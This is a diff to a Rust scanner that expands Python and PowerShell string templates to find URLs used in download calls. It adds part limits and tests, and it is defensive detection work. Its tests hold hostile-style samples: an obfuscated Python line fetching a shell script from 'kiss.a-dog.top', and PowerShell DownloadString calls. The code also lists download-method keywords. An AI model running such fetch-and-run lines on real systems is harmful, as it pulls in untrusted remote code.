@@ -24,6 +24,15 @@ const MAX_VALUE_LEN: usize = 256;
 const MAX_EXPANSIONS_PER_EXPR: usize = 16;
 const MAX_TOTAL_EXPANDED_URLS: usize = 64;
 const MAX_EXPR_DEPTH: usize = 8;
+/// The most pieces or arguments one template is built from. Each holds up to
+/// [`MAX_VALUES_PER_VAR`] values, copied for every mention of a variable.
+const MAX_PARTS_PER_EXPR: usize = 64;
+
+/// Add `part` to `parts`, or `None` when the expression already has
+/// [`MAX_PARTS_PER_EXPR`].
+fn add_part(parts: &mut Vec<Vec<String>>, part: Vec<String>) -> Option<()> {
+    (parts.len() < MAX_PARTS_PER_EXPR).then(|| parts.push(part))
+}
 
 /// Expand bounded Python variable and loop bindings in HTTP fetch calls.
 pub(super) fn scan_python(parsed: &ParsedFile<'_>, out: &mut Found<'_>) {
@@ -307,7 +316,7 @@ fn eval_py_expr(
             let mut parts = Vec::new();
             let mut cursor = node.walk();
             for child in node.named_children(&mut cursor) {
-                parts.push(eval_py_expr(child, bytes, vars, depth + 1)?);
+                add_part(&mut parts, eval_py_expr(child, bytes, vars, depth + 1)?)?;
             }
             combine_parts(parts)
         }
@@ -346,11 +355,11 @@ fn eval_py_string(
                 if text.len() > MAX_VALUE_LEN {
                     return None;
                 }
-                parts.push(vec![text.to_owned()]);
+                add_part(&mut parts, vec![text.to_owned()])?;
             }
             "interpolation" => {
                 let expr = child.child_by_field_name("expression")?;
-                parts.push(eval_py_expr(expr, bytes, vars, depth + 1)?);
+                add_part(&mut parts, eval_py_expr(expr, bytes, vars, depth + 1)?)?;
             }
             _ => return None,
         }
@@ -377,7 +386,7 @@ fn eval_py_percent_format(
         let mut out = Vec::new();
         let mut cursor = right.walk();
         for elem in right.named_children(&mut cursor) {
-            out.push(eval_py_expr(elem, bytes, vars, depth + 1)?);
+            add_part(&mut out, eval_py_expr(elem, bytes, vars, depth + 1)?)?;
         }
         out
     } else {
@@ -389,16 +398,16 @@ fn eval_py_percent_format(
     let mut rest = tmpl.as_str();
     while let Some(pos) = rest.find('%') {
         if pos > 0 {
-            parts.push(vec![rest[..pos].to_owned()]);
+            add_part(&mut parts, vec![rest[..pos].to_owned()])?;
         }
         let after = rest.get(pos + 1..)?;
         if let Some(tail) = after.strip_prefix('%') {
-            parts.push(vec!["%".to_owned()]);
+            add_part(&mut parts, vec!["%".to_owned()])?;
             rest = tail;
             continue;
         }
         if let Some(tail) = after.strip_prefix('s').or_else(|| after.strip_prefix('d')) {
-            parts.push(arg_lists.get(arg_idx)?.clone());
+            add_part(&mut parts, arg_lists.get(arg_idx)?.clone())?;
             arg_idx += 1;
             rest = tail;
             continue;
@@ -406,7 +415,7 @@ fn eval_py_percent_format(
         return None;
     }
     if !rest.is_empty() {
-        parts.push(vec![rest.to_owned()]);
+        add_part(&mut parts, vec![rest.to_owned()])?;
     }
     (arg_idx == arg_lists.len()).then(|| combine_parts(parts))?
 }
@@ -442,9 +451,12 @@ fn eval_py_str_format(
                 .child_by_field_name("name")
                 .and_then(|n| node_text(n, bytes))?;
             let v = arg.child_by_field_name("value")?;
+            if named.len() >= MAX_PARTS_PER_EXPR {
+                return None;
+            }
             named.insert(k, eval_py_expr(v, bytes, vars, depth + 1)?);
         } else {
-            positional.push(eval_py_expr(arg, bytes, vars, depth + 1)?);
+            add_part(&mut positional, eval_py_expr(arg, bytes, vars, depth + 1)?)?;
         }
     }
 
@@ -453,7 +465,7 @@ fn eval_py_str_format(
     let mut rest = tmpl.as_str();
     while let Some(open) = rest.find('{') {
         if open > 0 {
-            parts.push(vec![rest[..open].to_owned()]);
+            add_part(&mut parts, vec![rest[..open].to_owned()])?;
         }
         let after = rest.get(open + 1..)?;
         let close = after.find('}')?;
@@ -467,11 +479,11 @@ fn eval_py_str_format(
         } else {
             named.get(key)?.clone()
         };
-        parts.push(values);
+        add_part(&mut parts, values)?;
         rest = &after[close + 1..];
     }
     if !rest.is_empty() {
-        parts.push(vec![rest.to_owned()]);
+        add_part(&mut parts, vec![rest.to_owned()])?;
     }
     combine_parts(parts)
 }
@@ -650,10 +662,23 @@ fn collect_ps_method_call(
     if budget == 0 {
         return 0;
     }
-    let Some(text) = node_text(node, bytes) else {
+    // Read near the argument list, where the method is named, not whole: the
+    // receiver and arguments can hold a chain of calls, each its own node here.
+    const CALLEE_WINDOW: usize = 1024;
+    let mut cursor = node.walk();
+    let arguments = node
+        .named_children(&mut cursor)
+        .filter(|child| child.kind() == "argument_list")
+        .last()
+        .map_or(node.end_byte(), |arguments| arguments.start_byte());
+    let start = node
+        .start_byte()
+        .max(arguments.saturating_sub(CALLEE_WINDOW));
+    let end = node.end_byte().min(arguments.saturating_add(CALLEE_WINDOW));
+    let Some(callee) = bytes.get(start..end) else {
         return 0;
     };
-    let lower = text.to_ascii_lowercase();
+    let lower = String::from_utf8_lossy(callee).to_ascii_lowercase();
     if ![
         "downloadfile",
         "downloadstring",
@@ -842,16 +867,16 @@ fn eval_ps_format_op(
     let mut rest = tmpl.as_str();
     while let Some(open) = rest.find('{') {
         if open > 0 {
-            parts.push(vec![rest[..open].to_owned()]);
+            add_part(&mut parts, vec![rest[..open].to_owned()])?;
         }
         let after = rest.get(open + 1..)?;
         let close = after.find('}')?;
         let idx: usize = after[..close].parse().ok()?;
-        parts.push(arg_lists.get(idx)?.clone());
+        add_part(&mut parts, arg_lists.get(idx)?.clone())?;
         rest = &after[close + 1..];
     }
     if !rest.is_empty() {
-        parts.push(vec![rest.to_owned()]);
+        add_part(&mut parts, vec![rest.to_owned()])?;
     }
     combine_parts(parts)
 }
@@ -870,7 +895,7 @@ fn collect_ps_format_args(
         let mut out = Vec::new();
         let mut cursor = node.walk();
         for child in node.named_children(&mut cursor) {
-            out.push(eval_ps_expr(child, bytes, vars, depth + 1)?);
+            add_part(&mut out, eval_ps_expr(child, bytes, vars, depth + 1)?)?;
         }
         return (!out.is_empty()).then_some(out);
     }
@@ -889,7 +914,7 @@ fn expand_ps_template(tmpl: &str, vars: &HashMap<String, Vec<String>>) -> Option
         let b = bytes[i];
         if b == b'$' {
             if !literal.is_empty() {
-                parts.push(vec![std::mem::take(&mut literal)]);
+                add_part(&mut parts, vec![std::mem::take(&mut literal)])?;
             }
             let (name, next_i) = if bytes.get(i + 1) == Some(&b'{') {
                 let close = bytes[i + 2..].iter().position(|&c| c == b'}')?;
@@ -915,7 +940,7 @@ fn expand_ps_template(tmpl: &str, vars: &HashMap<String, Vec<String>>) -> Option
             if values.is_empty() {
                 return None;
             }
-            parts.push(values.clone());
+            add_part(&mut parts, values.clone())?;
             i = next_i;
             continue;
         }
@@ -927,7 +952,7 @@ fn expand_ps_template(tmpl: &str, vars: &HashMap<String, Vec<String>>) -> Option
         }
     }
     if !literal.is_empty() {
-        parts.push(vec![literal]);
+        add_part(&mut parts, vec![literal])?;
     }
     combine_parts(parts)
 }
@@ -1239,6 +1264,35 @@ print urllib2.urlopen('http://ki\s\s.a-d\og.t\o\p/t.sh').read()
         assert!(
             urls.contains(&"http://kiss.a-dog.top/t.sh"),
             "missing deobfuscated Python URL; got {urls:?}"
+        );
+    }
+
+    #[test]
+    fn a_method_named_beside_its_arguments_is_still_a_download() {
+        for call in [
+            "$wc.DownloadString.Invoke(\"http://$h/a\")",
+            "$wc.DownloadString(\"http://$h/a\").Trim()",
+        ] {
+            let script = format!("$h = '198.51.100.7'\n{call}\n");
+            let found = references_in_bytes(script.as_bytes(), "a.ps1");
+            assert!(
+                locators(&found.references).contains(&"http://198.51.100.7/a"),
+                "{call}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_template_of_endless_parts_is_not_expanded() {
+        let script = format!(
+            "import requests\nh = 'a'\nrequests.get(f\"http://b.test/{}\")\n",
+            "{h}".repeat(100)
+        );
+        let found = references_in_bytes(script.as_bytes(), "a.py");
+        assert!(
+            !locators(&found.references)
+                .iter()
+                .any(|url| url.contains("aaaa"))
         );
     }
 }
